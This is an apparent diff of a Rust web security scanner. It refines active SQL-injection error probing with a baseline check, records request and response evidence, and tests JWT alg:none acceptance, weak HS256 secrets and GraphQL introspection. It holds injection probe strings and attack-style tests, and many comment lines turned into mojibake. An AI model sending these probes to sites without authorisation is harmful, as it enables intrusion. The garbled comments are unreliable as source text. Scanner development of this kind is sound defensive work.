+        // Ã¢â€â‚¬Ã¢â€â‚¬ Sybase Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "sybase.jdbc",
         "com.sybase.jdbc",
-        // ── Informix ─────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Informix Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "com.informix.jdbc",
         "informixerror",
-        // ── JDBC / Java ORM (Hibernate, JPA) ─────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ JDBC / Java ORM (Hibernate, JPA) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "java.sql.sqlexception",
         "java.sql.syntax",
         "org.hibernate.exception",
@@ -3305,13 +4689,13 @@ async fn check_sql_error_probe(
         "entitymanager",
         "hibernateexception",
         "queryexception",
-        // ── PHP / Laravel / Symfony / Eloquent ───────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ PHP / Laravel / Symfony / Eloquent Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "sqlstate[",
         "illuminate\\database",
         "doctrine\\dbal",
         "a database error occurred",
         "invalid sql statement",
-        // ── Generic ──────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Generic Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "syntax error in query",
         "error in query expression",
         "nativeerror",
@@ -3320,7 +4704,7 @@ async fn check_sql_error_probe(
         "unexpected end of command",
     ];
 
-    // Multiple probe payloads — first match wins
+    // Multiple probe payloads Ã¢â‚¬â€ first match wins
     let probes: &[(&str, &str)] = &[
         ("'", "single-quote"),
         ("''", "doubled-quote"),
@@ -3333,7 +4717,34 @@ async fn check_sql_error_probe(
         ("1; WAITFOR DELAY '0:0:0'--", "mssql-timing"),
     ];
 
-    // ── Probe crawled URL params ───────────────────────────────────────────
+    // Ã¢â€â‚¬Ã¢â€â‚¬ Probe crawled URL params Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
+    // Baseline cache: fetch the unmodified URL once per URL and remember which
+    // signatures already appear there (e.g. docs/error-log pages), so a payload
+    // response is only flagged when a signature is newly introduced by the payload.
+    let mut baseline_cache: HashMap<String, HashSet<&str>> = HashMap::new();
+    async fn baseline_signatures<'a>(
+        client: &Client,
+        url: &Url,
+        sql_sigs: &[&'a str],
+        max_body_bytes: usize,
+    ) -> HashSet<&'a str> {
+        let mut present = HashSet::new();
+        let Ok(response) = client.get(url.clone()).send().await else {
+            return present;
+        };
+        let Ok(bytes) = response.bytes().await else {
+            return present;
+        };
+        let body =
+            String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_lowercase();
+        for sig in sql_sigs {
+            if body.contains(sig) {
+                present.insert(*sig);
+            }
+        }
+        present
+    }
+
     'pages: for url in crawled_urls {
         let orig_pairs: Vec<(String, String)> = url
             .query_pairs()
@@ -3356,6 +4767,7 @@ async fn check_sql_error_probe(
                 let Ok(response) = client.get(probe_url.clone()).send().await else {
                     continue;
                 };
+                let status = response.status().as_u16();
                 let Ok(bytes) = response.bytes().await else {
                     continue;
                 };
@@ -3363,16 +4775,33 @@ async fn check_sql_error_probe(
                     .to_lowercase();
 
                 for sig in sql_sigs {
-                    if body.contains(sig) {
-                        let idx = body.find(sig).unwrap_or(0);
-                        let start = idx.saturating_sub(30);
-                        let end = (idx + 120).min(body.len());
-                        findings.push(finding(
-                            rule, &probe_url, Some(probe_key.clone()), "active probe",
-                            format!("SQL error ({payload_name}): '{sig}' triggered with {probe_key}={payload}: ...{}...", sample(&body[start..end], 160)),
-                        ));
-                        break 'pages;
+                    if !body.contains(sig) {
+                        continue;
                     }
+                    let key = url.to_string();
+                    if !baseline_cache.contains_key(&key) {
+                        let sigs = baseline_signatures(client, url, sql_sigs, max_body_bytes).await;
+                        baseline_cache.insert(key.clone(), sigs);
+                    }
+                    if baseline_cache
+                        .get(&key)
+                        .is_some_and(|present| present.contains(sig))
+                    {
+                        // Signature already present on the unmodified page — not caused by the payload.
+                        continue;
+                    }
+                    let idx = body.find(sig).unwrap_or(0);
+                    let start = idx.saturating_sub(30);
+                    let end = (idx + 120).min(body.len());
+                    let mut sql_finding = finding(
+                        rule, &probe_url, Some(probe_key.clone()), "active probe",
+                        format!("SQL error ({payload_name}): '{sig}' triggered with {probe_key}={payload} (absent from baseline response): ...{}...", sample(&body[start..end], 160)),
+                    );
+                    sql_finding.evidence_request = Some(format!("GET {probe_url}"));
+                    sql_finding.evidence_response =
+                        Some(format!("HTTP {status}\n\n{}", sample(&body, 2000)));
+                    findings.push(sql_finding);
+                    break 'pages;
                 }
             }
         }
@@ -3382,19 +4811,30 @@ async fn check_sql_error_probe(
         return findings;
     }
 
-    // ── Fallback: generic param names on base URL ──────────────────────────
+    // Ã¢â€â‚¬Ã¢â€â‚¬ Fallback: generic param names on base URL Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
     let generic_params = [
         "id", "search", "q", "query", "user", "name", "page", "item", "cat", "category", "product",
         "article", "post", "tag", "sort", "order", "filter", "type", "lang", "key", "keyword",
     ];
-    'fallback: for param in &generic_params {
+    let mut fallback_cases = Vec::new();
+    append_common_param_cases(
+        &mut fallback_cases,
+        base_url,
+        crawled_urls,
+        &generic_params,
+        10,
+        5,
+    );
+    fallback_cases.truncate(60);
+
+    'fallback: for (url, orig_pairs, probe_key) in &fallback_cases {
         for (payload, payload_name) in probes.iter().take(3) {
             // only top 3 for fallback
-            let mut probe_url = base_url.clone();
-            probe_url.query_pairs_mut().append_pair(param, payload);
+            let probe_url = build_probe_url(url, orig_pairs, probe_key, payload);
             let Ok(response) = client.get(probe_url.clone()).send().await else {
                 continue;
             };
+            let status = response.status().as_u16();
             let Ok(bytes) = response.bytes().await else {
                 continue;
             };
@@ -3402,22 +4842,38 @@ async fn check_sql_error_probe(
                 String::from_utf8_lossy(&bytes[..bytes.len().min(max_body_bytes)]).to_lowercase();
 
             for sig in sql_sigs {
-                if body.contains(sig) {
-                    let idx = body.find(sig).unwrap_or(0);
-                    let start = idx.saturating_sub(30);
-                    let end = (idx + 120).min(body.len());
-                    findings.push(finding(
-                        rule,
-                        &probe_url,
-                        Some(param.to_string()),
-                        "active probe",
-                        format!(
-                            "SQL error ({payload_name}): '{sig}' with {param}={payload}: ...{}...",
-                            sample(&body[start..end], 160)
-                        ),
-                    ));
-                    break 'fallback;
+                if !body.contains(sig) {
+                    continue;
                 }
+                let key = url.to_string();
+                if !baseline_cache.contains_key(&key) {
+                    let sigs = baseline_signatures(client, url, sql_sigs, max_body_bytes).await;
+                    baseline_cache.insert(key.clone(), sigs);
+                }
+                if baseline_cache
+                    .get(&key)
+                    .is_some_and(|present| present.contains(sig))
+                {
+                    continue;
+                }
+                let idx = body.find(sig).unwrap_or(0);
+                let start = idx.saturating_sub(30);
+                let end = (idx + 120).min(body.len());
+                let mut sql_finding = finding(
+                    rule,
+                    &probe_url,
+                    Some(probe_key.to_string()),
+                    "active probe",
+                    format!(
+                        "SQL error ({payload_name}): '{sig}' with {probe_key}={payload} (absent from baseline response): ...{}...",
+                        sample(&body[start..end], 160)
+                    ),
+                );
+                sql_finding.evidence_request = Some(format!("GET {probe_url}"));
+                sql_finding.evidence_response =
+                    Some(format!("HTTP {status}\n\n{}", sample(&body, 2000)));
+                findings.push(sql_finding);
+                break 'fallback;
             }
         }
     }
@@ -3518,7 +4974,7 @@ fn exposure_signal(path: &str, body: &str, headers: &HeaderMap) -> bool {
             || content_type.contains("application/sql");
     }
 
-    // Archive / backup files — binary signatures
+    // Archive / backup files Ã¢â‚¬â€ binary signatures
     if lower_path.ends_with(".zip")
         || lower_path.ends_with(".tar")
         || lower_path.ends_with(".tar.gz")
@@ -3569,7 +5025,7 @@ fn exposure_signal(path: &str, body: &str, headers: &HeaderMap) -> bool {
         return lower_body.contains("-----begin");
     }
 
-    // Package manifests — any JSON with name+version
+    // Package manifests Ã¢â‚¬â€ any JSON with name+version
     if lower_path.ends_with("package.json") || lower_path.ends_with("composer.json") {
         return lower_body.contains("\"name\"") && lower_body.contains("\"version\"");
     }
@@ -3580,7 +5036,7 @@ fn exposure_signal(path: &str, body: &str, headers: &HeaderMap) -> bool {
         return lower_body.contains("version") && lower_body.len() > 200;
     }
 
-    // .htpasswd — colon-separated lines
+    // .htpasswd Ã¢â‚¬â€ colon-separated lines
     if lower_path.ends_with(".htpasswd") {
         return body.lines().any(|l| l.len() > 10 && l.contains(':'));
     }
@@ -3646,7 +5102,7 @@ fn exposure_signal(path: &str, body: &str, headers: &HeaderMap) -> bool {
             || lower_body.contains("password");
     }
 
-    // elmah.axd / trace.axd — ASP.NET diagnostic
+    // elmah.axd / trace.axd Ã¢â‚¬â€ ASP.NET diagnostic
     if lower_path.ends_with("elmah.axd") || lower_path.ends_with("trace.axd") {
         return lower_body.contains("error log")
             || lower_body.contains("application trace")
@@ -3743,7 +5199,84 @@ fn finding(
         evidence,
         remediation: rule.remediation.clone(),
         references: rule.references.clone(),
+        evidence_request: None,
+        evidence_response: None,
     }
+}
+
+fn set_http_evidence(
+    finding: &mut ScanFinding,
+    method: &str,
+    url: &Url,
+    request_body: Option<&str>,
+    status: u16,
+    response_headers: &HeaderMap,
+    response_body: &str,
+) {
+    finding.evidence_request = Some(format_probe_request(method, url, request_body));
+    finding.evidence_response = Some(format_probe_response(
+        status,
+        response_headers,
+        response_body,
+        2000,
+    ));
+}
+
+fn format_probe_request(method: &str, url: &Url, body: Option<&str>) -> String {
+    let mut output = format!("{} {}", method.to_uppercase(), url);
+    if let Some(body) = body.map(str::trim).filter(|value| !value.is_empty()) {
+        output.push_str("\n\n");
+        output.push_str(&sample(body, 2000));
+    }
+    output
+}
+
+fn format_probe_response(
+    status: u16,
+    headers: &HeaderMap,
+    body: &str,
+    max_body_chars: usize,
+) -> String {
+    let mut output = format!("HTTP {status}");
+    let header_summary = evidence_header_summary(headers);
+    if !header_summary.is_empty() {
+        output.push('\n');
+        output.push_str(&header_summary);
+    }
+    if !body.is_empty() {
+        output.push_str("\n\n");
+        output.push_str(&sample(body, max_body_chars));
+    }
+    output
+}
+
+fn evidence_header_summary(headers: &HeaderMap) -> String {
+    let mut lines = Vec::new();
+    for name in [
+        "content-type",
+        "location",
+        "set-cookie",
+        "access-control-allow-origin",
+        "access-control-allow-credentials",
+        "x-rulescan-crlf",
+    ] {
+        if let Some(value) = header_value(headers, name) {
+            let value = if name.eq_ignore_ascii_case("set-cookie") {
+                redact_cookie_header(&value)
+            } else {
+                sample(&value, 220)
+            };
+            lines.push(format!("{name}: {value}"));
+        }
+    }
+    lines.join("\n")
+}
+
+fn redact_cookie_header(value: &str) -> String {
+    let Some((name, _)) = value.split_once('=') else {
+        return "[set-cookie redacted]".to_string();
+    };
+    format!("{}=[redacted]", name.trim())
 }
 
 fn header_value(headers: &HeaderMap, name: &str) -> Option<String> {
@@ -3765,6 +5298,36 @@ fn same_origin(left: &Url, right: &Url) -> bool {
         && left.port_or_known_default() == right.port_or_known_default()
 }
 
+fn finalize_findings(findings: &mut Vec<ScanFinding>) {
+    findings.sort_by(|a, b| {
+        severity_rank(&b.severity)
+            .cmp(&severity_rank(&a.severity))
+            .then_with(|| confidence_rank(&b.confidence).cmp(&confidence_rank(&a.confidence)))
+            .then_with(|| a.title.cmp(&b.title))
+            .then_with(|| a.url.cmp(&b.url))
+    });
+
+    let mut seen = HashSet::new();
+    findings.retain(|finding| seen.insert(finding_dedupe_key(finding)));
+}
+
+fn finding_dedupe_key(finding: &ScanFinding) -> String {
+    let location = finding
+        .parameter
+        .as_deref()
+        .filter(|value| !value.trim().is_empty())
+        .unwrap_or(&finding.location)
+        .trim()
+        .to_lowercase();
+
+    let url = finding.url.trim().to_lowercase();
+    if finding.location.eq_ignore_ascii_case("response header") {
+        return format!("response-header|{url}|{location}");
+    }
+
+    format!("{}|{url}|{location}", finding.id.to_lowercase())
+}
+
 fn severity_rank(severity: &str) -> u8 {
     match severity.to_lowercase().as_str() {
         "critical" => 5,
@@ -3772,6 +5335,15 @@ fn severity_rank(severity: &str) -> u8 {
         "medium" => 3,
         "low" => 2,
         "info" => 1,
+        _ => 0,
+    }
+}
+
+fn confidence_rank(confidence: &str) -> u8 {
+    match confidence.to_lowercase().as_str() {
+        "high" => 3,
+        "medium" => 2,
+        "low" => 1,
         _ => 0,
     }
 }
@@ -3789,7 +5361,7 @@ fn sample(value: &str, max_chars: usize) -> String {
     output
 }
 
-// ─── JWT Storage Detection (passive) ───────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬ JWT Storage Detection (passive) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 fn check_jwt_storage_detect(page: &PageSnapshot, rule: &Rule, findings: &mut Vec<ScanFinding>) {
     // Detect setItem calls with JWT-like key names in inline JS
@@ -3834,6 +5406,8 @@ fn check_jwt_storage_detect(page: &PageSnapshot, rule: &Rule, findings: &mut Vec
                         evidence: sample(snippet, 120),
                         remediation: rule.remediation.clone(),
                         references: rule.references.clone(),
+                        evidence_request: None,
+                        evidence_response: None,
                     });
                     return; // one finding per page is enough
                 }
@@ -3843,7 +5417,7 @@ fn check_jwt_storage_detect(page: &PageSnapshot, rule: &Rule, findings: &mut Vec
     }
 }
 
-// ─── JWT Weak Signing Probe (active) ───────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬ JWT Weak Signing Probe (active) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_jwt_weak(
     client: &Client,
@@ -3906,7 +5480,7 @@ async fn check_jwt_weak(
             continue;
         };
 
-        // ── Test 1: alg:none ──────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Test 1: alg:none Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         // Build token with alg:none header + original payload + empty signature
         let none_header = r#"{"alg":"none","typ":"JWT"}"#;
         let none_header_b64 = base64_url_encode(none_header.as_bytes());
@@ -3922,8 +5496,11 @@ async fn check_jwt_weak(
                     .send()
                     .await
                 {
+                    let status = resp.status().as_u16();
+                    let headers = resp.headers().clone();
+                    let body = response_text(resp, max_body_bytes).await;
                     // Success means server accepted a signature-less JWT
-                    if resp.status().as_u16() == 200 {
+                    if status == 200 {
                         findings.push(ScanFinding {
                             id: rule.id.clone(),
                             title: rule.title.clone(),
@@ -3938,14 +5515,24 @@ async fn check_jwt_weak(
                             ),
                             remediation: rule.remediation.clone(),
                             references: rule.references.clone(),
+                            evidence_request: Some(format!(
+                                "GET {}\n{}: Bearer <alg:none token>",
+                                url, header_name
+                            )),
+                            evidence_response: Some(format_probe_response(
+                                status,
+                                &headers,
+                                &body,
+                                2000,
+                            )),
                         });
-                        return findings; // confirmed — one finding is enough
+                        return findings; // confirmed Ã¢â‚¬â€ one finding is enough
                     }
                 }
             }
         }
 
-        // ── Test 2: weak HS256 secret brute-force ─────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Test 2: weak HS256 secret brute-force Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         // Only try if original token uses HS256
         if !header_str.contains("\"HS256\"")
             && !header_str.contains("\"HS384\"")
@@ -4002,6 +5589,8 @@ async fn check_jwt_weak(
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: None,
+                    evidence_response: None,
                 });
                 return findings;
             }
@@ -4054,7 +5643,7 @@ fn verify_hs256(signing_input: &[u8], expected_b64: &str, secret: &[u8]) -> bool
     computed_b64 == expected_b64
 }
 
-// ─── GraphQL Probe (active) ─────────────────────────────────────────────────
+// Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬ GraphQL Probe (active) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
 
 async fn check_graphql(
     client: &Client,
@@ -4080,9 +5669,9 @@ async fn check_graphql(
         "/playground",
     ];
 
-    // Introspection query — minimal version
+    // Introspection query Ã¢â‚¬â€ minimal version
     let introspection_query = r#"{"query":"{ __schema { queryType { name } } }"}"#;
-    // Injection probe — check if field errors reveal interesting info
+    // Injection probe Ã¢â‚¬â€ check if field errors reveal interesting info
     let injection_probe = r#"{"query":"{ __typename }"}"#;
 
     for path in &graphql_paths {
@@ -4101,6 +5690,7 @@ async fn check_graphql(
         };
 
         let status = resp.status().as_u16();
+        let headers = resp.headers().clone();
         let raw = resp.text().await.unwrap_or_default();
         let cap = raw.len().min(max_body_bytes);
         let body = raw[..cap].to_string();
@@ -4123,6 +5713,8 @@ async fn check_graphql(
                 ),
                 remediation: rule.remediation.clone(),
                 references: rule.references.clone(),
+                evidence_request: Some(format_probe_request("POST", &url, Some(introspection_query))),
+                evidence_response: Some(format_probe_response(status, &headers, &body, 2000)),
             });
             return findings; // one confirmed endpoint is enough
         }
@@ -4147,6 +5739,8 @@ async fn check_graphql(
             else {
                 continue;
             };
+            let probe_status = probe_resp.status().as_u16();
+            let probe_headers = probe_resp.headers().clone();
             let probe_body = probe_resp.text().await.unwrap_or_default();
             if probe_body.contains("\"__typename\"") || probe_body.contains("\"data\"") {
                 findings.push(ScanFinding {
@@ -4158,10 +5752,17 @@ async fn check_graphql(
                     parameter: Some("POST body".to_string()),
                     location: path.to_string(),
                     evidence: format!(
-                        "GraphQL endpoint detected at {path} (introspection disabled). Basic __typename query succeeded — endpoint is live and executable."
+                        "GraphQL endpoint detected at {path} (introspection disabled). Basic __typename query succeeded Ã¢â‚¬â€ endpoint is live and executable."
                     ),
                     remediation: rule.remediation.clone(),
                     references: rule.references.clone(),
+                    evidence_request: Some(format_probe_request("POST", &url, Some(injection_probe))),
+                    evidence_response: Some(format_probe_response(
+                        probe_status,
+                        &probe_headers,
+                        &probe_body,
+                        2000,
+                    )),
                 });
                 return findings;
             }
@@ -4171,9 +5772,9 @@ async fn check_graphql(
     findings
 }
 
-// ═══════════════════════════════════════════════════════════════════════════
